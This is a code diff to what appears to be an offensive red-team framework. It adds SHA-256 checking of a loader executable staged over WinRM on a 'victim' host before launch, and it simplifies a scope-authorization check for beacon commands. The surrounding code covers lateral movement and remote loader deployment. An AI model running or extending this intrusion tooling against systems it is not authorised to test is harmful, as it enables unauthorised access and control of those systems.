@@ -31,6 +31,7 @@ from __future__ import annotations
 
 import argparse
 import contextlib
+import hashlib
 import json
 import logging
 import os
@@ -659,33 +660,9 @@ def _handoff_worker(
 
             def _authorize_beacon_command(command: str) -> str:
                 """Scope-gate a beacon-loop command against the payload scope."""
-                try:
-                    from cli.scope_guard import (
-                        ScopeMode,
-                        normalize_scope,
-                        target_in_deny,
-                        target_in_scope,
-                    )
-                    from core.command_scope import command_scope_refusal
-                    from core.config import load_payload
+                from core.command_scope import payload_scope_refusal
 
-                    payload = load_payload() or {}
-                    mode = ScopeMode.from_value(payload.get("scope_enforcement"))
-                    scope = normalize_scope(payload.get("scope"))
-                    deny = normalize_scope(payload.get("scope_deny"))
-                    if mode is ScopeMode.OFF or (not scope and not deny):
-                        return ""
-
-                    def _check_host(host: str) -> str:
-                        if deny and target_in_deny(host, deny):
-                            return f"scope denied: {host}"
-                        if scope and not target_in_scope(host, scope):
-                            return f"scope {host} not authorized"
-                        return ""
-
-                    return command_scope_refusal(command, _check_host, lambda _network: "")
-                except Exception as exc:
-                    return f"scope check unavailable: {exc}"[:300]
+                return payload_scope_refusal(command)
 
             def run_lateral(peers: list[str], options: dict) -> None:
                 """Run the operator-side lateral chain for every discovered peer."""
@@ -1183,6 +1160,47 @@ def _compressloader_stale(payload: dict, sessions_dir: Path | None = None) -> bo
     return False
 
 
+def _parse_certutil_hash(output: str) -> str:
+    """Return the SHA-256 line printed by ``certutil -hashfile``.
+
+    Args:
+        output: WinRM command output.
+
+    Returns:
+        Lowercase 64-char hex digest, or "" when no hash line is present.
+    """
+    for line in (output or "").splitlines():
+        candidate = line.replace(" ", "").strip().lower()
+        if len(candidate) == 64 and all(char in "0123456789abcdef" for char in candidate):
+            return candidate
+    return ""
+
+
+def _remote_loader_hash(target: str, user: str, password: str, tlog: Callable[[str], None]) -> str:
+    """Hash the fetched loader on the target with certutil.
+
+    Args:
+        target: Victim address.
+        user: WinRM user.
+        password: WinRM password.
+        tlog: Log callback.
+
+    Returns:
+        Lowercase SHA-256 hex digest, or "" when certutil is unavailable.
+    """
+    ok, output = _winrm_exec(
+        target,
+        user,
+        password,
+        "certutil -hashfile %TEMP%\\loader4.exe SHA256",
+        _WINRM_VERIFY_TIMEOUT_S,
+    )
+    if not ok:
+        tlog("[handoff] certutil hash check unavailable; keeping the size-only verification")
+        return ""
+    return _parse_certutil_hash(output)
+
+
 def _parse_loader_size(output: str) -> int:
     """Return the staged loader size reported by a fetch command.
 
@@ -1307,6 +1325,16 @@ def _deploy_windows_loader_winrm(
             "the target fetched a 404/error page, not the loader"
         )
         return False
+    expected_hash = hashlib.sha256(staged_loader.read_bytes()).hexdigest()
+    remote_hash = _remote_loader_hash(target, user, password, tlog)
+    if remote_hash and remote_hash != expected_hash:
+        tlog(
+            f"[handoff] winrm fetch hash mismatch: target={remote_hash[:16]}.. "
+            f"staged={expected_hash[:16]}..; refusing to fire a tampered loader"
+        )
+        return False
+    if remote_hash:
+        tlog("[handoff] winrm fetch verified by SHA-256")
     ok, output = _winrm_exec_ps(target, user, password, fire_ps, _WINRM_EXEC_TIMEOUT_S)
     if not ok:
         tail = (output or "").strip()[-300:].replace("\n", " | ")
